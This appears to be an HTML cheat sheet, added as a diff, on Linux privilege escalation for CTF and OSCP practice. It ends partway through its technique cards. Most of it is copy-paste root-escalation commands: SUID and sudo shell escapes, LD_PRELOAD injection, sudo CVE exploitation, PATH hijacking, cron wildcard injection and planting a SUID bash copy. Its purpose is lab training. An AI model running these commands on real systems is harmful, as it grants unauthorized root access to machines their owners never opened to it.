@@ -1,0 +1,1075 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Linux PrivEsc Cheat Sheet (CTF / OSCP)</title>
+<meta name="claude:search" content="A one-page Linux privilege escalation cheat sheet for CTFs, HackTheBox and OSCP. A sticky left sidebar navigates a visual decision chart, a numbered attack flowchart, ten technique cards with copy-paste enumeration and exploit commands (SUID, sudo, PATH, cron, capabilities, writable passwd, NFS, groups, SSH, kernel), and a bundled bash enumeration script. Dark near-black palette with green and blue accents, two-column layout, scannable reference styled like an HTB CWES cheat sheet.">
+<style>
+:root{
+  --bg:#0b0e14;--panel:#121722;--panel2:#0f131c;--line:#222a3a;
+  --ink:#e6edf3;--dim:#9aa6b8;--accent:#39d98a;--accent2:#4aa8ff;
+  --code:#0a0d13;--cmdink:#d7e3f4;
+  --t-red:#ff6b6b;--t-blue:#4aa8ff;--t-purple:#c77dff;--t-yellow:#ffd166;
+  --mono:ui-monospace,"JetBrains Mono","SF Mono",Menlo,Consolas,monospace;
+  --sans:system-ui,-apple-system,"Segoe UI",Roboto,Inter,sans-serif;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth;scroll-padding-top:70px}
+body{margin:0;background:var(--bg);color:var(--ink);font-family:var(--sans);font-size:15px;line-height:1.5}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important;scroll-behavior:auto!important}}
+a{color:var(--accent2);text-decoration:none}
+a:hover{text-decoration:underline}
+code{font-family:var(--mono)}
+h1,h2,h3{margin:0;line-height:1.2}
+</style>
+</head>
+<body>
+
+<style>
+.top{position:sticky;top:0;z-index:30;background:rgba(11,14,20,.92);backdrop-filter:blur(8px);border-bottom:1px solid var(--line)}
+.top .in{max-width:1180px;margin:0 auto;padding:12px 24px;display:flex;align-items:baseline;gap:12px}
+.top h1{font-size:16px;font-weight:700;color:var(--ink)}
+.top .st{font-size:13px;color:var(--dim)}
+</style>
+<header class="top"><div class="in">
+  <h1>Linux Privilege Escalation</h1>
+  <span class="st">CTF / OSCP cheat sheet</span>
+</div></header>
+
+<style>
+.wrap{max-width:1180px;margin:0 auto;padding:24px;display:grid;grid-template-columns:220px 1fr;gap:28px;align-items:start}
+nav.side{position:sticky;top:70px;background:var(--panel2);border:1px solid var(--line);border-radius:12px;padding:14px 12px;font-size:13.5px}
+nav.side .grp{color:var(--dim);font-size:11px;letter-spacing:.5px;text-transform:uppercase;margin:12px 6px 5px}
+nav.side .grp:first-child{margin-top:0}
+nav.side a{display:block;color:var(--dim);padding:4px 8px;border-radius:6px}
+nav.side a:hover{color:var(--ink);background:#1a2130;text-decoration:none}
+main{min-width:0}
+@media (max-width:860px){
+  .wrap{grid-template-columns:1fr;padding:18px}
+  nav.side{display:none}
+}
+</style>
+<div class="wrap">
+
+<nav class="side">
+  <div class="grp">Start</div>
+  <a href="#bchart">Decision chart</a>
+  <a href="#flow">Attack flowchart</a>
+  <div class="grp">Techniques</div>
+  <a href="#t-suid">SUID / SGID</a>
+  <a href="#t-sudo">Sudo misconfig</a>
+  <a href="#t-sudover">Sudo version CVEs</a>
+  <a href="#t-path">PATH hijack</a>
+  <a href="#t-cron">Cron jobs</a>
+  <a href="#t-cap">Capabilities</a>
+  <a href="#t-passwd">Writable /etc/passwd</a>
+  <a href="#t-nfs">NFS no_root_squash</a>
+  <a href="#t-group">Group membership</a>
+  <a href="#t-ssh">SSH keys</a>
+  <div class="grp">Deeper enum (often missed)</div>
+  <a href="#t-creds">Local credential hunt</a>
+  <a href="#t-services">Local-only services</a>
+  <a href="#t-systemd">systemd units / timers</a>
+  <a href="#t-ld">LD_PRELOAD / lib hijack</a>
+  <a href="#t-hashes">Readable hashes → crack</a>
+  <div class="grp">Last resort</div>
+  <a href="#t-kernel">Kernel exploit</a>
+  <div class="grp">Automation</div>
+  <a href="#auto">Enum script</a>
+</nav>
+
+<main>
+
+<style>
+.lede{background:linear-gradient(180deg,var(--panel),var(--panel2));border:1px solid var(--line);border-radius:12px;padding:16px 18px;color:var(--dim)}
+.lede b{color:var(--ink)}
+h2.sec{font-size:20px;color:var(--ink);margin:30px 0 14px;padding-bottom:8px;border-bottom:1px solid var(--line);display:flex;align-items:center;gap:10px}
+h2.sec::before{content:"";width:10px;height:10px;border-radius:3px;background:var(--accent);display:inline-block}
+.sub{color:var(--dim);font-size:13.5px;margin:-6px 0 16px}
+</style>
+<div class="lede">
+  <b>Land as a low-privileged user, leave as UID 0.</b> Enumerate, find what is out of place, exploit it, read root.txt. Work the flowchart top to bottom, stop at the first hit, open its card for the commands. The script at the end runs the same checks faster.
+  <br><br>Two habits catch the paths tutorials miss. Harvest before you escalate. Read every config, history file, database and backup you can touch, and keep a running list of every credential, hash and key, because the intended path is more often a password in <code>wp-config.php</code> or a MySQL table than a misconfigured binary. And look inward. The box almost always runs services bound to <code>127.0.0.1</code> that your scan never saw, so <code>ss -tlnp</code> matters as much as the SUID find. Local credential hunting and local-only services are where LinPEAS buries the answer, so each has its own card below.
+</div>
+
+<style>
+.phase{display:grid;grid-template-columns:44px 1fr;gap:12px;margin:10px 0}
+.phase .num{font-family:var(--mono);color:var(--accent);background:var(--code);border:1px solid var(--line);border-radius:9px;display:flex;align-items:center;justify-content:center;font-size:15px;font-weight:600}
+.phase.start .num{color:var(--ink)}
+.phase.end .num{color:var(--t-red)}
+.pbody{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:12px 14px}
+.pbody.endb{border-color:#4a2730}
+.pq{font-weight:600;font-size:14.5px;margin-bottom:8px}
+.pbranch{margin-top:8px;font-size:13px;color:var(--dim)}
+.pbranch .yes{color:var(--t-red);font-weight:600}
+.pbranch .yes.ok{color:var(--accent)}
+</style>
+<style>
+.bchart{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:14px;overflow-x:auto;margin:6px 0 4px}
+.bchart svg{height:440px;width:auto;display:block}
+.bchart-hint{color:var(--dim);font-size:12px;margin:0 0 6px;font-family:var(--mono)}
+@media print{.bchart{overflow:visible}.bchart svg{height:auto;width:100%}.bchart-hint{display:none}}
+</style>
+<h2 class="sec" id="bchart">Decision chart</h2>
+<p class="sub">The map view of the walkthrough below. Match what your enumeration turned up to a branch, then open its numbered step for the commands. Configuration findings first, kernel last.</p>
+<p class="bchart-hint">scroll horizontally to see every branch &rarr;</p>
+<div class="bchart"><svg viewBox="0 0 2230 502" xmlns="http://www.w3.org/2000/svg" style="background:transparent"><defs><marker id="ah" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="8" markerHeight="8" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#b9c2d0"/></marker><filter id="soft" x="-20%" y="-20%" width="140%" height="140%"><feDropShadow dx="1.5" dy="2" stdDeviation="1.5" flood-color="#000" flood-opacity="0.35"/></filter></defs><text x="1115.0" y="24" text-anchor="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="15" font-weight="700" fill="#9aa6b8">Decision chart  -  match the finding, open the numbered step below</text><path d="M1115.0,83.0 L1115.0,98.0" stroke="#b9c2d0" stroke-width="1.3" fill="none" marker-end="url(#ah)"/><path d="M1058.8,238.0 L1058.8,245.0 Q1058.8,254.0 1049.8,254.0 L188.0,254.0 Q179.0,254.0 179.0,263.0 L179.0,344.0" stroke="#b9c2d0" stroke-width="1.2" fill="none" marker-end="url(#ah)"/><g transform="translate(179.0,254.0)"><rect x="-79.6" y="-11" width="159.2" height="22" rx="4" fill="#2b2b2b" opacity="0.92"/><text x="0" y="0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="12" fill="#e6edf3">sudo -l shows a binary</text></g><path d="M1071.3,238.0 L1071.3,256.6 Q1071.3,265.6 1062.3,265.6 L396.0,265.6 Q387.0,265.6 387.0,274.6 L387.0,344.0" stroke="#b9c2d0" stroke-width="1.2" fill="none" marker-end="url(#ah)"/><g transform="translate(387.0,265.6)"><rect x="-56.5" y="-11" width="113.0" height="22" rx="4" fill="#2b2b2b" opacity="0.92"/><text x="0" y="0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="12" fill="#e6edf3">SUID / SGID bit</text></g><path d="M1083.8,238.0 L1083.8,268.1 Q1083.8,277.1 1074.8,277.1 L604.0,277.1 Q595.0,277.1 595.0,286.1 L595.0,344.0" stroke="#b9c2d0" stroke-width="1.2" fill="none" marker-end="url(#ah)"/><g transform="translate(595.0,277.1)"><rect x="-96.1" y="-11" width="192.2" height="22" rx="4" fill="#2b2b2b" opacity="0.92"/><text x="0" y="0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="12" fill="#e6edf3">Writable script run as root</text></g><path d="M1096.3,238.0 L1096.3,279.7 Q1096.3,288.7 1087.3,288.7 L812.0,288.7 Q803.0,288.7 803.0,297.7 L803.0,344.0" stroke="#b9c2d0" stroke-width="1.2" fill="none" marker-end="url(#ah)"/><g transform="translate(803.0,288.7)"><rect x="-129.1" y="-11" width="258.2" height="22" rx="4" fill="#2b2b2b" opacity="0.92"/><text x="0" y="0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="12" fill="#e6edf3">Root script, relative PATH / wildcard</text></g><path d="M1108.8,238.0 L1108.8,291.2 Q1108.8,300.2 1099.8,300.2 L1020.0,300.2 Q1011.0,300.2 1011.0,309.2 L1011.0,344.0" stroke="#b9c2d0" stroke-width="1.2" fill="none" marker-end="url(#ah)"/><g transform="translate(1011.0,300.2)"><rect x="-76.3" y="-11" width="152.6" height="22" rx="4" fill="#2b2b2b" opacity="0.92"/><text x="0" y="0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="12" fill="#e6edf3">Capability via getcap</text></g><path d="M1121.2,238.0 L1121.2,291.2 Q1121.2,300.2 1130.2,300.2 L1210.0,300.2 Q1219.0,300.2 1219.0,309.2 L1219.0,344.0" stroke="#b9c2d0" stroke-width="1.2" fill="none" marker-end="url(#ah)"/><g transform="translate(1219.0,300.2)"><rect x="-129.1" y="-11" width="258.2" height="22" rx="4" fill="#2b2b2b" opacity="0.92"/><text x="0" y="0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="12" fill="#e6edf3">Creds in history / config / DB / .ssh</text></g><path d="M1133.7,238.0 L1133.7,279.7 Q1133.7,288.7 1142.7,288.7 L1418.0,288.7 Q1427.0,288.7 1427.0,297.7 L1427.0,344.0" stroke="#b9c2d0" stroke-width="1.2" fill="none" marker-end="url(#ah)"/><g transform="translate(1427.0,288.7)"><rect x="-106.0" y="-11" width="212.0" height="22" rx="4" fill="#2b2b2b" opacity="0.92"/><text x="0" y="0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="12" fill="#e6edf3">Writable /etc/passwd or shadow</text></g><path d="M1146.2,238.0 L1146.2,268.1 Q1146.2,277.1 1155.2,277.1 L1626.0,277.1 Q1635.0,277.1 1635.0,286.1 L1635.0,344.0" stroke="#b9c2d0" stroke-width="1.2" fill="none" marker-end="url(#ah)"/><g transform="translate(1635.0,277.1)"><rect x="-99.4" y="-11" width="198.8" height="22" rx="4" fill="#2b2b2b" opacity="0.92"/><text x="0" y="0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="12" fill="#e6edf3">In docker / lxd / disk group</text></g><path d="M1158.7,238.0 L1158.7,256.6 Q1158.7,265.6 1167.7,265.6 L1834.0,265.6 Q1843.0,265.6 1843.0,274.6 L1843.0,344.0" stroke="#b9c2d0" stroke-width="1.2" fill="none" marker-end="url(#ah)"/><g transform="translate(1843.0,265.6)"><rect x="-115.9" y="-11" width="231.8" height="22" rx="4" fill="#2b2b2b" opacity="0.92"/><text x="0" y="0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="12" fill="#e6edf3">Service runs as root on localhost</text></g><path d="M1171.2,238.0 L1171.2,245.0 Q1171.2,254.0 1180.2,254.0 L2042.0,254.0 Q2051.0,254.0 2051.0,263.0 L2051.0,344.0" stroke="#b9c2d0" stroke-width="1.2" fill="none" marker-end="url(#ah)"/><g transform="translate(2051.0,254.0)"><rect x="-86.2" y="-11" width="172.4" height="22" rx="4" fill="#2b2b2b" opacity="0.92"/><text x="0" y="0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="12" fill="#e6edf3">Old kernel, nothing else</text></g><rect x="965.0" y="56.0" width="300" height="54" rx="27" fill="#0f2a1a" stroke="#39d98a" stroke-width="1.4" filter="url(#soft)"/><text x="1115.0" y="74.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#c9ffe4"><tspan x="1115.0" y="74.0">Low-priv shell, TTY stabilized.</tspan><tspan x="1115.0" y="92.0">linpeas + manual enum done.</tspan></text><polygon points="1115.0,98 1185.0,168 1115.0,238 1045.0,168" fill="#0f2a1a" stroke="#39d98a" stroke-width="1.4" filter="url(#soft)"/><text x="1115.0" y="159.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#c9ffe4"><tspan x="1115.0" y="159.0">What did enum</tspan><tspan x="1115.0" y="177.0">turn up?</tspan></text><rect x="91.0" y="344.0" width="176" height="62" rx="12" fill="#3a1113" stroke="#ff6b6b" stroke-width="1.4" filter="url(#soft)"/><text x="179.0" y="366.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#ffd7d7"><tspan x="179.0" y="366.0">GTFOBins that</tspan><tspan x="179.0" y="384.0">binary to root</tspan></text><rect x="299.0" y="344.0" width="176" height="80" rx="12" fill="#3a1113" stroke="#ff6b6b" stroke-width="1.4" filter="url(#soft)"/><text x="387.0" y="366.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#ffd7d7"><tspan x="387.0" y="366.0">GTFOBins the SUID</tspan><tspan x="387.0" y="384.0">binary, else abuse</tspan><tspan x="387.0" y="402.0">its own logic</tspan></text><rect x="507.0" y="344.0" width="176" height="98" rx="12" fill="#3a1113" stroke="#ff6b6b" stroke-width="1.4" filter="url(#soft)"/><text x="595.0" y="366.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#ffd7d7"><tspan x="595.0" y="366.0">Inject a shell in the</tspan><tspan x="595.0" y="384.0">script&#x27;s language,</tspan><tspan x="595.0" y="402.0">then SUID bash or</tspan><tspan x="595.0" y="420.0">a reverse shell</tspan></text><rect x="715.0" y="344.0" width="176" height="98" rx="12" fill="#3a1113" stroke="#ff6b6b" stroke-width="1.4" filter="url(#soft)"/><text x="803.0" y="366.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#ffd7d7"><tspan x="803.0" y="366.0">PATH hijack, or</tspan><tspan x="803.0" y="384.0">wildcard injection</tspan><tspan x="803.0" y="402.0">(tar/rsync</tspan><tspan x="803.0" y="420.0">--checkpoint)</tspan></text><rect x="923.0" y="344.0" width="176" height="80" rx="12" fill="#3a1113" stroke="#ff6b6b" stroke-width="1.4" filter="url(#soft)"/><text x="1011.0" y="366.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#ffd7d7"><tspan x="1011.0" y="366.0">cap_setuid on</tspan><tspan x="1011.0" y="384.0">python/perl, then</tspan><tspan x="1011.0" y="402.0">GTFOBins</tspan></text><rect x="1131.0" y="344.0" width="176" height="80" rx="12" fill="#102a3a" stroke="#4aa8ff" stroke-width="1.4" filter="url(#soft)"/><text x="1219.0" y="366.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#cfe9ff"><tspan x="1219.0" y="366.0">su or ssh as the</tspan><tspan x="1219.0" y="384.0">higher user, and</tspan><tspan x="1219.0" y="402.0">spray the ledger</tspan></text><rect x="1339.0" y="344.0" width="176" height="80" rx="12" fill="#3a1113" stroke="#ff6b6b" stroke-width="1.4" filter="url(#soft)"/><text x="1427.0" y="366.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#ffd7d7"><tspan x="1427.0" y="366.0">Add a UID-0 user</tspan><tspan x="1427.0" y="384.0">with a hash you</tspan><tspan x="1427.0" y="402.0">control, then su</tspan></text><rect x="1547.0" y="344.0" width="176" height="80" rx="12" fill="#3a1113" stroke="#ff6b6b" stroke-width="1.4" filter="url(#soft)"/><text x="1635.0" y="366.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#ffd7d7"><tspan x="1635.0" y="366.0">Group-specific</tspan><tspan x="1635.0" y="384.0">escape to mount or</tspan><tspan x="1635.0" y="402.0">run the root fs</tspan></text><rect x="1755.0" y="344.0" width="176" height="80" rx="12" fill="#102a3a" stroke="#4aa8ff" stroke-width="1.4" filter="url(#soft)"/><text x="1843.0" y="366.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#cfe9ff"><tspan x="1843.0" y="366.0">Port-forward it out,</tspan><tspan x="1843.0" y="384.0">exploit locally with</tspan><tspan x="1843.0" y="402.0">root context</tspan></text><rect x="1963.0" y="344.0" width="176" height="80" rx="12" fill="#3a1113" stroke="#ff6b6b" stroke-width="1.4" filter="url(#soft)"/><text x="2051.0" y="366.0" text-anchor="middle" dominant-baseline="middle" font-family='"trebuchet ms",verdana,arial,sans-serif' font-size="14" font-weight="400" fill="#ffd7d7"><tspan x="2051.0" y="366.0">Kernel exploit LAST,</tspan><tspan x="2051.0" y="384.0">noisy and can crash</tspan><tspan x="2051.0" y="402.0">the box</tspan></text></svg></div>
+
+<h2 class="sec" id="flow">The attack flowchart</h2>
+<p class="sub">Cheapest and safest vectors first, kernel exploit last. Each step is one command. A hit sends you to the matching card.</p>
+
+<div class="phase start">
+  <div class="num">0</div>
+  <div class="pbody">
+    <div class="pq">START, orient yourself</div>
+    <div class="cmd"><code>id; whoami; groups; sudo -l; uname -a; cat /etc/os-release</code><button class="copy">copy</button></div>
+    <div class="pbranch">These six answers point at a vector more often than anything else.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">1</div>
+  <div class="pbody">
+    <div class="pq">In a powerful group?</div>
+    <div class="cmd"><code>id   # docker, lxd, lxc, disk, adm, sudo, wheel</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-group">Group membership</a>. Often root on its own.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">2</div>
+  <div class="pbody">
+    <div class="pq">Any sudo rights?</div>
+    <div class="cmd"><code>sudo -l</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-sudo">Sudo</a>. Check each allowed binary on GTFOBins.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">3</div>
+  <div class="pbody">
+    <div class="pq">Unusual SUID / SGID binary?</div>
+    <div class="cmd"><code>find / -perm -4000 -type f 2&gt;/dev/null</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-suid">SUID</a>. A custom one that calls a bare command &rarr; <a href="#t-path">PATH hijack</a>.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">4</div>
+  <div class="pbody">
+    <div class="pq">A dangerous capability?</div>
+    <div class="cmd"><code>getcap -r / 2&gt;/dev/null</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-cap">Capabilities</a>. cap_setuid on python is instant root.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">5</div>
+  <div class="pbody">
+    <div class="pq">Writable cron script or dir?</div>
+    <div class="cmd"><code>cat /etc/crontab; ls -la /etc/cron.* ; ./pspy64</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-cron">Cron</a>. A writable script or its folder runs your code as root.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">6</div>
+  <div class="pbody">
+    <div class="pq">Writable sensitive file?</div>
+    <div class="cmd"><code>ls -l /etc/passwd /etc/shadow /etc/sudoers</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-passwd">Writable /etc/passwd</a>. Add a UID 0 line.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">7</div>
+  <div class="pbody">
+    <div class="pq">NFS export with no_root_squash?</div>
+    <div class="cmd"><code>cat /etc/exports ; showmount -e TARGET</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-nfs">NFS</a>. Plant a root-owned SUID binary from your box.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">8</div>
+  <div class="pbody">
+    <div class="pq">Reusable SSH keys or creds?</div>
+    <div class="cmd"><code>find / -name id_rsa 2&gt;/dev/null ; cat ~/.bash_history</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-ssh">SSH keys</a>. Reuse a private key, or write root's authorized_keys.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">9</div>
+  <div class="pbody">
+    <div class="pq">Creds in a config, DB, history or backup?</div>
+    <div class="cmd"><code>grep -riE 'pass|secret|token|db_' /var/www /etc /opt 2&gt;/dev/null</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-creds">Local credential hunt</a>. Then try the password as root (<code>su</code>), on SSH, and in every local service.</div>
+  </div>
+</div>
+<div class="phase">
+  <div class="num">10</div>
+  <div class="pbody">
+    <div class="pq">A service listening only on localhost?</div>
+    <div class="cmd"><code>ss -tlnp ; ss -xlp   # 127.0.0.1-only ports your nmap never saw</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">YES &rarr;</span> <a href="#t-services">Local-only services</a>. A root-run MySQL/Redis/panel, or tunnel it out and attack with the web sheet.</div>
+  </div>
+</div>
+<div class="phase end">
+  <div class="num">11</div>
+  <div class="pbody endb">
+    <div class="pq">Nothing above, kernel is old?</div>
+    <div class="cmd"><code>uname -r ; searchsploit linux kernel &lt;ver&gt;</code><button class="copy">copy</button></div>
+    <div class="pbranch"><span class="yes">LAST RESORT &rarr;</span> <a href="#t-kernel">Kernel exploit</a>. Can crash the box, so prove nothing else works first.</div>
+  </div>
+</div>
+
+<style>
+.cmd{position:relative;background:var(--code);border:1px solid var(--line);border-radius:9px;padding:9px 70px 9px 11px;margin:0}
+.cmd code{display:block;font-size:13px;color:var(--cmdink);white-space:pre;overflow-x:auto}
+.cmd .tok-c{color:var(--dim)}
+.copy{position:absolute;top:6px;right:6px;background:var(--panel);border:1px solid var(--line);color:var(--dim);border-radius:6px;font-size:11px;font-family:var(--mono);padding:2px 8px;cursor:pointer}
+.copy:hover{color:var(--accent);border-color:#1f5134}
+.copy.done{color:var(--accent);border-color:#1f5134}
+
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(330px,1fr));gap:14px}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:14px 16px;scroll-margin-top:70px}
+.card h3{font-family:var(--mono);font-size:15px;color:var(--ink);display:flex;align-items:baseline;gap:8px}
+.card h3 .n{color:var(--dim);font-size:13px}
+.card h3 .tag{margin-left:auto;font-family:var(--sans);font-size:10.5px;letter-spacing:.4px;text-transform:uppercase;border:1px solid var(--line);border-radius:20px;padding:2px 9px;color:var(--dim)}
+.tag.green{color:var(--accent);border-color:#1f5134}
+.tag.blue{color:var(--t-blue);border-color:#1d3a57}
+.tag.purple{color:var(--t-purple);border-color:#3e2a57}
+.tag.yellow{color:var(--t-yellow);border-color:#4a3c13}
+.tag.red{color:var(--t-red);border-color:#4a2730}
+.row{margin-top:11px}
+.chip{display:inline-block;font-size:10px;font-weight:700;letter-spacing:.5px;padding:2px 7px;border-radius:4px;margin-bottom:5px}
+.chip.find{background:#123021;color:var(--accent)}
+.chip.go{background:#3a1620;color:var(--t-red)}
+.chip.why{background:#33290c;color:var(--t-yellow)}
+.why-text{font-size:13px;color:var(--dim);margin:0}
+.why-text code{color:var(--cmdink)}
+</style>
+<h2 class="sec" id="techniques">Technique cards</h2>
+<p class="sub">Every card is the same three steps. Find it, fire it, know why. The commands are copy-paste ready, and the why is what lets you spot the vector on a box no tutorial covered.</p>
+<div class="grid">
+
+  <div class="card" id="t-suid">
+    <h3><span class="n">04</span> SUID / SGID <span class="tag green">quick win</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>find / -perm -4000 -type f 2&gt;/dev/null
+find / -perm -2000 -type f 2&gt;/dev/null</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># match the binary on GTFOBins, e.g. suid find:</span>
+find . -exec /bin/sh -p \; -quit</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">The SUID bit makes a file run as its owner. When the owner is root, any shell the binary spawns is a root shell. The <code>-p</code> keeps the privileges.</p></div>
+  </div>
+
+  <div class="card" id="t-sudo">
+    <h3><span class="n">05</span> Sudo misconfig <span class="tag green">quick win</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>sudo -l</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code>sudo vim -c ':!/bin/sh'
+sudo awk 'BEGIN {system("/bin/sh")}'
+<span class="tok-c"># if env_keep keeps LD_PRELOAD:</span>
+sudo LD_PRELOAD=/tmp/x.so &lt;allowed_cmd&gt;</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">An editor, pager or interpreter allowed as root was never meant to be a boundary. Its own shell-out feature escapes to root. LD_PRELOAD loads your library into the root process at startup.</p></div>
+  </div>
+
+  <div class="card" id="t-sudover">
+    <h3><span class="n">05b</span> Sudo version CVEs <span class="tag yellow">often missed</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>sudo -V | head -1   <span class="tok-c"># the version alone is the vuln check</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># &lt; 1.9.5p2  Baron Samedit heap overflow, no sudo rights needed:</span>
+<span class="tok-c"># CVE-2021-3156 -- git clone worawit/CVE-2021-3156, make, ./sudo-hax</span>
+<span class="tok-c"># 1.8.0-1.9.12p1 with sudoedit allowed  CVE-2023-22809:</span>
+EDITOR='vim -- /etc/passwd' sudoedit /allowed/file   <span class="tok-c"># edit any file as root</span>
+<span class="tok-c"># chained to root: add a 0:0 line to /etc/passwd (see card 09)</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">Sudo itself has had root bugs that need no sudo rights at all, so version-check it before assuming the misconfig card is the only sudo path. Baron Samedit (below 1.9.5p2) is a universal local root. The sudoedit flaw lets an allowed edit escape to any file. The check costs two seconds and gets skipped constantly.</p></div>
+  </div>
+
+  <div class="card" id="t-path">
+    <h3><span class="n">06</span> PATH hijack <span class="tag blue">chains SUID</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code><span class="tok-c"># bare command names inside a SUID binary</span>
+strings ./suidbin ; ltrace ./suidbin</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code>cd /tmp
+echo '/bin/bash -p' &gt; tar
+chmod +x tar
+export PATH=/tmp:$PATH
+/usr/local/bin/backup   <span class="tok-c"># calls tar</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">A bare command name is resolved through your PATH. A root binary that calls <code>tar</code> without a full path runs whatever <code>tar</code> you put first on the PATH.</p></div>
+  </div>
+
+  <div class="card" id="t-cron">
+    <h3><span class="n">07</span> Cron jobs <span class="tag blue">common</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>cat /etc/crontab
+ls -la /etc/cron.d/ /etc/cron.daily/
+./pspy64   <span class="tok-c"># catches hidden/timed jobs</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># writable script a root job runs:</span>
+echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' &gt;&gt; job.sh
+<span class="tok-c"># wildcard injection (root runs: tar * ):</span>
+touch -- '--checkpoint=1'
+touch -- '--checkpoint-action=exec=sh shell.sh'</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">The job runs as root, so anything you can change about what it executes runs as root. A wildcard hands your crafted filenames into the command as options.</p></div>
+  </div>
+
+  <div class="card" id="t-cap">
+    <h3><span class="n">08</span> Capabilities <span class="tag yellow">often missed</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>getcap -r / 2&gt;/dev/null</code><button class="copy">copy</button></div></div>
